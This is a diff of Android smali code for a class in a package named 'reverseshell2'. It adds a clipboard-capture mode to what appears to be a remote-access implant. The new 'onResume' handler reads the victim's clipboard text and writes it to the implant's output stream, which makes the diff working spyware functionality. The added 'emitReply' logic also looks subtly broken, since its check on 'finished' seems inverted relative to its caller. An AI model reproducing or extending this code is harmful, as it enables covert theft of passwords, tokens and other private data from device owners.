@@ -5,6 +5,8 @@
 # static fields
 .field public static finished:Z
 
+.field public static mode:Ljava/lang/String;
+
 .field public static out:Ljava/io/OutputStream;
 
 .field public static self:Lcom/example/reverseshell2/screenCapture;
@@ -63,6 +65,38 @@
     const-string v2, "UTF-8"
 
     invoke-virtual {v1, v2}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
+
+    move-result-object v1
+
+    invoke-virtual {v0, v1}, Ljava/io/OutputStream;->write([B)V
+    :try_end_0
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
+
+    :catch_0
+    :cond_end
+    return-void
+.end method
+
+.method public static emitReply(Ljava/lang/String;)V
+    .locals 4
+    .param p0, "text"    # Ljava/lang/String;
+
+    sget-boolean v0, Lcom/example/reverseshell2/screenCapture;->finished:Z
+
+    if-eqz v0, :cond_end
+
+    const/4 v0, 0x1
+
+    sput-boolean v0, Lcom/example/reverseshell2/screenCapture;->finished:Z
+
+    :try_start_0
+    sget-object v0, Lcom/example/reverseshell2/screenCapture;->out:Ljava/io/OutputStream;
+
+    if-eqz v0, :cond_end
+
+    const-string v1, "UTF-8"
+
+    invoke-virtual {p0, v1}, Ljava/lang/String;->getBytes(Ljava/lang/String;)[B
 
     move-result-object v1
 
@@ -167,6 +201,109 @@
     invoke-static {}, Lcom/example/reverseshell2/screenCapture;->finishSelf()V
 
     :cond_done
+    return-void
+.end method
+
+.method protected onResume()V
+    .locals 4
+
+    invoke-super {p0}, Landroid/app/Activity;->onResume()V
+
+    const-string v0, "clip"
+
+    sget-object v1, Lcom/example/reverseshell2/screenCapture;->mode:Ljava/lang/String;
+
+    invoke-virtual {v0, v1}, Ljava/lang/String;->equals(Ljava/lang/Object;)Z
+
+    move-result v0
+
+    if-eqz v0, :cond_end
+
+    sget-boolean v0, Lcom/example/reverseshell2/screenCapture;->finished:Z
+
+    if-nez v0, :cond_end
+
+    :try_start_0
+    const-string v0, "clipboard"
+
+    invoke-virtual {p0, v0}, Lcom/example/reverseshell2/screenCapture;->getSystemService(Ljava/lang/String;)Ljava/lang/Object;
+
+    move-result-object v0
+
+    check-cast v0, Landroid/content/ClipboardManager;
+
+    if-eqz v0, :cond_fail
+
+    invoke-virtual {v0}, Landroid/content/ClipboardManager;->hasPrimaryClip()Z
+
+    move-result v1
+
+    if-eqz v1, :cond_fail
+
+    invoke-virtual {v0}, Landroid/content/ClipboardManager;->getPrimaryClip()Landroid/content/ClipData;
+
+    move-result-object v0
+
+    if-eqz v0, :cond_fail
+
+    const/4 v1, 0x0
+
+    invoke-virtual {v0, v1}, Landroid/content/ClipData;->getItemAt(I)Landroid/content/ClipData$Item;
+
+    move-result-object v0
+
+    invoke-virtual {v0}, Landroid/content/ClipData$Item;->getText()Ljava/lang/CharSequence;
+
+    move-result-object v0
+
+    if-eqz v0, :cond_fail
+
+    invoke-static {v0}, Ljava/lang/String;->valueOf(Ljava/lang/Object;)Ljava/lang/String;
+
+    move-result-object v0
+
+    new-instance v1, Ljava/lang/StringBuilder;
+
+    invoke-direct {v1}, Ljava/lang/StringBuilder;-><init>()V
+
+    invoke-virtual {v1, v0}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v1
+
+    const-string v2, "\n"
+
+    invoke-virtual {v1, v2}, Ljava/lang/StringBuilder;->append(Ljava/lang/String;)Ljava/lang/StringBuilder;
+
+    move-result-object v1
+
+    invoke-virtual {v1}, Ljava/lang/StringBuilder;->toString()Ljava/lang/String;
+
+    move-result-object v1
+
+    invoke-static {v1}, Lcom/example/reverseshell2/screenCapture;->emitReply(Ljava/lang/String;)V
+
+    goto :cond_done
+
+    :cond_fail
+    const-string v1, "No Clipboard Data Present\n"
+
+    invoke-static {v1}, Lcom/example/reverseshell2/screenCapture;->emitReply(Ljava/lang/String;)V
+    :try_end_0
+    .catch Ljava/lang/Exception; {:try_start_0 .. :try_end_0} :catch_0
+
+    goto :cond_done
+
+    :catch_0
+    move-exception v0
+
+    const-string v1, "No Clipboard Data Present\n"
+
+    invoke-static {v1}, Lcom/example/reverseshell2/screenCapture;->emitReply(Ljava/lang/String;)V
+
+    :cond_done
+    invoke-static {}, Lcom/example/reverseshell2/screenCapture;->finishSelf()V
+
+    :cond_end
     return-void
 .end method
 
